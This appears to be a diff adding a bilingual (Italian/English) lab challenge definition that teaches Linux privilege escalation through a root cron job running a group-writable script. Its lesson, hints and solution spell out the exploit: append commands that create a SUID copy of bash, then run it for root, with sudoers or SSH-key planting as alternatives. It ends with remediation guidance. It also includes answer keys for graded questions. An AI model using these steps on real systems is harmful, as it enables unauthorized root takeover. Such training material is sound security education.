@@ -1,0 +1,209 @@
+id: pe02-cron
+path: privesc
+area: privesc
+level: facile
+score: 4
+order: 2
+tags: [privesc, cron, scheduled-task, writable-script, file-permissions]
+guides: [privesc-linux, linux-base, report]
+cwes: [250, 732, 269]
+title: {it: "PE02 · Da utente a root con un cron scrivibile", en: "PE02 · From user to root with a writable cron job"}
+summary:
+  it: "Un lavoro pianificato gira come root ogni minuto ed esegue uno script che il tuo gruppo può modificare. Scrivi dentro quello script e fatti consegnare i privilegi di root."
+  en: "A scheduled job runs as root every minute and executes a script your group can modify. Write into that script and have root hand you its privileges."
+lesson:
+  it: |
+    ## Lavori pianificati che girano come root
+    Molti sistemi eseguono compiti periodici (backup, pulizie, sincronizzazioni) tramite **cron**, spesso
+    **come root**. Se riesci a influenzare *cosa* viene eseguito, il lavoro di root diventa il tuo.
+
+    ## Dove si guarda
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d /etc/cron.*/
+    ```
+    Ogni riga di cron indica l'orario, **l'utente** con cui gira e il **comando o script** eseguito.
+
+    ## Il difetto: lo script è scrivibile
+    Il problema non è il cron in sé, ma i **permessi** di ciò che esegue. Se lo script lanciato da root è
+    scrivibile dal tuo utente o dal tuo gruppo, puoi aggiungervi comandi che verranno eseguiti **come root**:
+    ```
+    ls -l /opt/manutenzione/pulizia.sh
+    # -rwxrwxr-x root staff2 ...   <- il gruppo puo scrivere
+    id                             # sei nel gruppo staff2?
+    ```
+    Un modo classico di "prendere" root è farsi copiare una shell con il bit SUID:
+    ```
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    ```
+    eseguita da root, poi `/tmp/rootbash -p` apre una shell con privilegi di root. Lo strumento **pspy**
+    permette di vedere i processi pianificati senza essere root.
+
+    La guida *Privilege escalation Linux* contiene la checklist completa (cron è una delle prime voci).
+  en: |
+    ## Scheduled jobs that run as root
+    Many systems run periodic tasks (backups, cleanups, syncs) through **cron**, often **as root**. If you
+    can influence *what* gets executed, root's job becomes yours.
+
+    ## Where to look
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d /etc/cron.*/
+    ```
+    Each cron line gives the schedule, the **user** it runs as and the **command or script** executed.
+
+    ## The flaw: the script is writable
+    The problem is not cron itself, but the **permissions** of what it runs. If the script launched by root
+    is writable by your user or group, you can append commands that will run **as root**:
+    ```
+    ls -l /opt/manutenzione/pulizia.sh
+    # -rwxrwxr-x root staff2 ...   <- the group can write
+    id                             # are you in the staff2 group?
+    ```
+    A classic way to "grab" root is to have it copy a shell with the SUID bit:
+    ```
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    ```
+    run by root, then `/tmp/rootbash -p` opens a shell with root privileges. The tool **pspy** lets you
+    watch scheduled processes without being root.
+
+    The *Linux privilege escalation* guide has the full checklist (cron is one of the first items).
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sulla postazione operatore della *Ditta Morandi*, **10.66.32.10**,
+    con le credenziali **operatore / operatore**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/operatore/user.txt`);
+    2. trova il lavoro pianificato che gira come root, sfrutta un permesso sbagliato e **diventa root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **ogni quanto** gira il lavoro e **quale file**
+       hai potuto modificare.
+
+    Nota: il lavoro gira **una volta al minuto**, quindi dopo aver preparato l'attacco potresti dover
+    aspettare fino a 60 secondi.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s operator workstation, **10.66.32.10**, with the
+    credentials **operatore / operatore**.
+
+    Goals:
+    1. read the user flag (`/home/operatore/user.txt`);
+    2. find the scheduled job that runs as root, abuse a wrong permission and **become root**;
+    3. read the final flag (`/root/root.txt`) and note **how often** the job runs and **which file** you
+       were able to modify.
+
+    Note: the job runs **once a minute**, so after setting up the attack you may need to wait up to 60
+    seconds.
+networks:
+  - {name: lan, subnet: 10.66.32.0/24, attacker: true}
+hosts:
+  - {name: opbox, build: box, hostname: opbox, ips: {lan: 10.66.32.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 20, host: opbox, path: /home/operatore/user.txt, owner: "operatore:operatore", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 45, host: opbox, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: interval, points: 5, prompt: {it: "Ogni quanti minuti gira il lavoro pianificato?", en: "Every how many minutes does the scheduled job run?"}, answers: ["1", "un minuto", "one", "ogni minuto", "re:1 ?min"]}
+  - {id: script, points: 10, prompt: {it: "Qual e il percorso completo dello script scrivibile eseguito da root?", en: "What is the full path of the writable script run by root?"}, answers: ["/opt/manutenzione/pulizia.sh", "re:/opt/manutenzione/pulizia\\.sh"]}
+  - {id: group, points: 5, prompt: {it: "Grazie a quale gruppo puoi modificare quello script?", en: "Thanks to which group can you modify that script?"}, answers: ["staff2", "re:staff2"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso cerca i lavori pianificati: `cat /etc/crontab` e `ls -la /etc/cron.d`. Guarda con quale utente girano.", en: "After login look for scheduled jobs: `cat /etc/crontab` and `ls -la /etc/cron.d`. Check which user they run as."}}
+  - {cost: 5, text: {it: "Il cron esegue `/opt/manutenzione/pulizia.sh` come root. Controlla i permessi con `ls -l`: il tuo gruppo puo scriverci.", en: "The cron runs `/opt/manutenzione/pulizia.sh` as root. Check the permissions with `ls -l`: your group can write to it."}}
+  - {cost: 8, text: {it: "Aggiungi in fondo allo script: `cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash`. Aspetta un minuto, poi `/tmp/rootbash -p` e `cat /root/root.txt`.", en: "Append to the script: `cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash`. Wait a minute, then `/tmp/rootbash -p` and `cat /root/root.txt`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh operatore@10.66.32.10        # password: operatore
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt                # accenna a una pulizia automatica in /opt/manutenzione
+    id                               # gruppi: operatore, staff2
+    ```
+
+    ## 2. Trova il lavoro pianificato
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d
+    cat /etc/cron.d/manutenzione
+    # * * * * * root /opt/manutenzione/pulizia.sh   -> gira come root ogni minuto
+    ```
+    Controlla i permessi dello script eseguito:
+    ```
+    ls -l /opt/manutenzione/pulizia.sh
+    # -rwxrwxr-x root staff2 ...   -> il gruppo staff2 puo scrivere, e tu sei in staff2
+    ```
+
+    ## 3. Inietta nel cron e prendi root
+    Aggiungi un comando che, eseguito da root, ti lascia una shell SUID:
+    ```
+    cat >> /opt/manutenzione/pulizia.sh <<'EOF'
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    EOF
+    ```
+    Aspetta che scatti il minuto successivo, poi:
+    ```
+    ls -l /tmp/rootbash             # -rwsr-xr-x root  -> ha il bit SUID di root
+    /tmp/rootbash -p
+    id                              # euid=0(root)
+    cat /root/root.txt
+    ```
+    (`-p` fa sì che bash non abbassi i privilegi.) In alternativa si poteva aggiungere `operatore` ai
+    sudoer o copiare una chiave SSH in `/root/.ssh/`.
+
+    ## Perché succede e come si corregge
+    - **Script scrivibile eseguito da root** (CWE-732, permessi errati): un lavoro pianificato come root non
+      deve mai eseguire file modificabili da utenti non privilegiati. Rimedio: lo script deve essere
+      `root:root` e **non** scrivibile dal gruppo (`chmod 755`), e la cartella che lo contiene va protetta
+      allo stesso modo.
+    - **Privilegio eccessivo del gruppo** (CWE-269): dare a un gruppo di utenti la scrittura su risorse di
+      sistema equivale a dargli root. Rimedio: separare ciò che gli operatori possono cambiare da ciò che
+      esegue root.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh operatore@10.66.32.10        # password: operatore
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt                # mentions an automatic cleanup in /opt/manutenzione
+    id                               # groups: operatore, staff2
+    ```
+
+    ## 2. Find the scheduled job
+    ```
+    cat /etc/crontab
+    ls -la /etc/cron.d
+    cat /etc/cron.d/manutenzione
+    # * * * * * root /opt/manutenzione/pulizia.sh   -> runs as root every minute
+    ```
+    Check the permissions of the script it runs:
+    ```
+    ls -l /opt/manutenzione/pulizia.sh
+    # -rwxrwxr-x root staff2 ...   -> group staff2 can write, and you are in staff2
+    ```
+
+    ## 3. Inject into the cron and take root
+    Append a command that, run by root, leaves you a SUID shell:
+    ```
+    cat >> /opt/manutenzione/pulizia.sh <<'EOF'
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    EOF
+    ```
+    Wait for the next minute to tick, then:
+    ```
+    ls -l /tmp/rootbash             # -rwsr-xr-x root  -> has root's SUID bit
+    /tmp/rootbash -p
+    id                              # euid=0(root)
+    cat /root/root.txt
+    ```
+    (`-p` keeps bash from dropping privileges.) Alternatively you could add `operatore` to the sudoers or
+    copy an SSH key into `/root/.ssh/`.
+
+    ## Why it happens and how to fix it
+    - **Writable script run by root** (CWE-732, wrong permissions): a job scheduled as root must never run
+      files that unprivileged users can modify. Fix: the script must be `root:root` and **not** group-writable
+      (`chmod 755`), and the directory holding it must be protected the same way.
+    - **Excessive group privilege** (CWE-269): giving a group of users write access to system resources is
+      the same as giving them root. Fix: separate what operators may change from what root runs.
